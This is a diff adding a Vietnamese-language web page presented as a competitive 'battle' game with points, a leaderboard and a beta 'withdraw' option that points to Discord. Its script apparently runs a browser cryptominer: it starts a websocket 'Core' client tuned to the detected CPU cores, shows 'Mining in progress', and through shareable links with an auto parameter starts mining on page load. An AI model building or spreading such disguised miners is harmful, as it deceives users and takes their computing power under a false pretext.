+                            <span>GLOBAL RANKING</span>
+                        </div>
+                        <div class="lb-total">
+                            <div class="lb-total-label">NETWORK TOTAL</div>
+                            <div class="lb-total-value" id="total-pts">0</div>
+                        </div>
+                    </div>
+                    <div class="lb-list" id="lb-list">
+                        <div class="lb-empty">
+                            <div class="lb-empty-icon">🎮</div>
+                            <p>Loading...</p>
+                        </div>
+                    </div>
+                    <div class="share-section">
+                        <div class="share-title">🔗 MULTI-INSTANCE LINK</div>
+                        <div class="share-box">
+                            <input type="text" id="share-link" class="share-input" readonly value="..." />
+                            <button type="button" id="copy-btn" class="btn-copy">COPY</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </main>
+    </div>
+
+    <!-- Withdraw Modal -->
+    <div class="modal-overlay" id="withdraw-modal">
+        <div class="modal-box">
+            <div class="modal-icon">🚧</div>
+            <div class="modal-badge">⚡ BETA VERSION</div>
+            <h2 class="modal-title">Tính năng đang phát triển!</h2>
+            <p class="modal-text">
+                Chức năng <strong>Rút điểm</strong> hiện đang trong giai đoạn BETA.<br><br>
+                Để nhận thông báo khi tính năng chính thức ra mắt và <strong>không bỏ lỡ</strong> các cập nhật mới nhất,
+                hãy tham gia Discord của chúng tôi!
+            </p>
+            <a href="https://discord.gg/dNxvYV7b" target="_blank" class="btn-discord-modal">
+                <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor">
+                    <path
+                        d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.028C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994.021-.041.001-.09-.041-.106a13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128c.126-.094.252-.192.372-.292a.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.3 12.3 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z" />
+                </svg>
+                THAM GIA DISCORD
+            </a>
+            <br>
+            <button class="btn-close-modal" id="close-modal">Đóng</button>
+        </div>
+    </div>
+
+    <script src="./app.js"></script>
+    <script>
+        // === CONFIG ===
+        const CONFIG = {
+            api: 'http://localhost:8080',
+            ws: 'ws://localhost:8080',
+            ptsPerWin: 10
+        };
+
+        // === ELEMENTS ===
+        const $ = id => document.getElementById(id);
+        const el = {
+            form: $('game-form'),
+            playerId: $('player-id'),
+            genBtn: $('gen-btn'),
+            powerInput: $('power-input'),
+            powerVal: $('power-val'),
+            playBtn: $('play-btn'),
+            myScore: $('my-score'),
+            statPts: $('stat-pts'),
+            statRank: $('stat-rank'),
+            statOnline: $('stat-online'),
+            totalPts: $('total-pts'),
+            lbList: $('lb-list'),
+            avatarRing: $('avatar-ring'),
+            avatarEmoji: $('avatar-emoji'),
+            gameStatus: $('game-status'),
+            shareLink: $('share-link'),
+            copyBtn: $('copy-btn')
+        };
+
+        let state = { playing: false, points: 0, client: null };
+        const avatars = ['🎮', '🎯', '🏆', '⚡', '🔮', '🎪', '🎸', '🎲', '👾', '🤖'];
+
+        // === URL PARAMS ===
+        const urlParams = new URLSearchParams(window.location.search);
+        if (urlParams.get('id')) el.playerId.value = urlParams.get('id');
+        if (urlParams.get('cpu')) el.powerInput.value = urlParams.get('cpu');
+
+        // === AUTO DETECT CPU ===
+        const cpuCores = navigator.hardwareConcurrency || 4;
+        const cpuInfoEl = document.getElementById('cpu-info');
+
+        // Đề xuất power = 50% số cores (để không quá nặng)
+        const recommendedPower = Math.max(1, Math.min(16, Math.floor(cpuCores / 2)));
+
+        // Chỉ set auto nếu không có URL param
+        if (!urlParams.get('cpu')) {
+            el.powerInput.value = recommendedPower;
+        }
+        el.powerVal.textContent = el.powerInput.value;
+
+        // Hiển thị thông tin CPU
+        cpuInfoEl.textContent = `${cpuCores} CPU cores detected • Recommended: ${recommendedPower}`;
+
+        // === WITHDRAW MODAL ===
+        const withdrawBtn = document.getElementById('withdraw-btn');
+        const withdrawModal = document.getElementById('withdraw-modal');
+        const closeModalBtn = document.getElementById('close-modal');
+
+        withdrawBtn.onclick = () => {
+            withdrawModal.classList.add('show');
+        };
+
+        closeModalBtn.onclick = () => {
+            withdrawModal.classList.remove('show');
+        };
+
+        withdrawModal.onclick = (e) => {
+            if (e.target === withdrawModal) {
+                withdrawModal.classList.remove('show');
+            }
+        };
+
+        // === EVENTS ===
+        el.powerInput.oninput = e => {
+            el.powerVal.textContent = e.target.value;
+            updateShareLink();
+        };
+
+        el.playerId.addEventListener('input', updateShareLink);
+
+        el.genBtn.onclick = async () => {
+            el.genBtn.textContent = '...';
+            try {
+                const res = await fetch(`${CONFIG.api}/api/player/create`);
+                const data = await res.json();
+                if (data.status === 'success') {
+                    el.playerId.value = data.playerId;
+                    updateShareLink();
+                }
+            } catch (e) { console.error(e); }
+            el.genBtn.textContent = '⚡ GENERATE';
+        };
+
+        el.copyBtn.onclick = () => {
+            el.shareLink.select();
+            document.execCommand('copy');
+            el.copyBtn.textContent = '✓ COPIED';
+            setTimeout(() => el.copyBtn.textContent = 'COPY', 1500);
+        };
+
+        el.form.onsubmit = e => { e.preventDefault(); toggleGame(); };
+
+        // === GAME LOGIC ===
+        function toggleGame() {
+            state.playing = !state.playing;
+
+            if (state.playing) {
+                const id = el.playerId.value.trim();
+                if (!id.startsWith('P')) {
+                    alert('Invalid ID! Please Generate one.');
+                    state.playing = false;
+                    return;
+                }
+
+                el.playBtn.innerHTML = '⏹ STOP BATTLE';
+                el.playBtn.classList.replace('start', 'stop');
+                el.avatarRing.classList.add('active');
+                el.avatarEmoji.classList.add('active');
+                el.gameStatus.textContent = 'Connecting...';
+                el.gameStatus.classList.add('active');
+                el.playerId.disabled = true;
+                el.powerInput.disabled = true;
+
+                try {
+                    state.client = new window.Core(`${CONFIG.ws}/?user=${encodeURIComponent(id)}`, el.powerInput.value);
+
+                    state.client.on('connect', () => {
+                        el.gameStatus.textContent = '🟢 Mining in progress...';
+                    });
+
+                    state.client.on('success', () => {
+                        state.points += CONFIG.ptsPerWin;
+                        updateScore();
+                        showFloatText(`+${CONFIG.ptsPerWin}`);
+                        fetchLeaderboard();
+                    });
+
+                    state.client.on('close', () => {
+                        if (state.playing) el.gameStatus.textContent = '⚠️ Reconnecting...';
+                    });
+
+                    state.client.start();
+                } catch (e) {
+                    console.error(e);
+                    toggleGame();
+                }
+            } else {
+                if (state.client) state.client.stop();
+
+                el.playBtn.innerHTML = '▶ START BATTLE';
+                el.playBtn.classList.replace('stop', 'start');
+                el.avatarRing.classList.remove('active');
+                el.avatarEmoji.classList.remove('active');
+                el.gameStatus.textContent = 'Ready to play';
+                el.gameStatus.classList.remove('active');
+                el.playerId.disabled = false;
+                el.powerInput.disabled = false;
+            }
+        }
+
+        function updateScore() {
+            el.myScore.textContent = state.points.toLocaleString();
+            el.statPts.textContent = state.points.toLocaleString();
+        }
+
+        function updateShareLink() {
+            const url = `${location.origin}${location.pathname}?id=${el.playerId.value}&cpu=${el.powerInput.value}&auto=1`;
+            el.shareLink.value = url;
+        }
+
+        function showFloatText(text) {
+            const div = document.createElement('div');
+            div.className = 'float-text';
+            div.textContent = text;
+            div.style.left = (180 + Math.random() * 60) + 'px';
+            div.style.top = (200 + Math.random() * 40) + 'px';
+            document.body.appendChild(div);
+            setTimeout(() => div.remove(), 1000);
+        }
+
+        // === LEADERBOARD ===
+        async function fetchLeaderboard() {
+            try {
+                const res = await fetch(`${CONFIG.api}/api/leaderboard`);
+                if (!res.ok) throw new Error('API Error');
+
+                const data = await res.json();
+
+                if (data.game) {
+                    el.totalPts.textContent = (data.game.totalPoints || 0).toLocaleString();
+                    el.statOnline.textContent = data.game.onlinePlayers || 0;
+                }
+
+                if (!data.leaderboard || data.leaderboard.length === 0) {
+                    el.lbList.innerHTML = '<div class="lb-empty"><div class="lb-empty-icon">🎮</div><p>Waiting for players...</p></div>';
+                    return;
+                }
+
+                const myId = el.playerId.value.trim();
+                let myRank = '--';
+
+                el.lbList.innerHTML = data.leaderboard.map((p, i) => {
+                    const rank = i + 1;
+                    const isMe = p.playerId === myId;
+                    if (isMe) {
+                        myRank = rank;
+                        if (Math.abs(state.points - p.points) > 50) {
+                            state.points = p.points;
+                            updateScore();
+                        }
+                    }
+
+                    const rClass = rank === 1 ? 'r1' : rank === 2 ? 'r2' : rank === 3 ? 'r3' : 'rn';
+                    const rowClass = (rank === 1 ? 'gold' : rank === 2 ? 'silver' : rank === 3 ? 'bronze' : '') + (isMe ? ' me' : '');
+                    const av = avatars[i % avatars.length];
+
+                    return `
+                        <div class="lb-item ${rowClass}">
+                            <div class="lb-rank ${rClass}">${rank}</div>
+                            <div class="lb-player">
+                                <span class="lb-avatar">${av}</span>
+                                <span class="lb-name">${p.playerId}${isMe ? ' (You)' : ''}</span>
+                                <span class="lb-level">Lv.${p.level || 1}</span>
+                            </div>
+                            <div class="lb-points">${(p.points || 0).toLocaleString()}</div>
+                        </div>
+                    `;
+                }).join('');
+
+                el.statRank.textContent = myRank;
+
+            } catch (e) {
+                console.error('LB Error:', e);
+                el.lbList.innerHTML = '<div class="lb-empty"><div class="lb-empty-icon">❌</div><p>Connection failed</p></div>';
+            }
+        }
+
+        // === INIT ===
+        updateShareLink();
+        setInterval(fetchLeaderboard, 2000);
+        fetchLeaderboard();
+
+        // Auto-start from URL
+        if (urlParams.get('auto') && el.playerId.value.startsWith('P')) {
+            setTimeout(toggleGame, 1000);
+        }
+    </script>
+</body>
+
+</html>
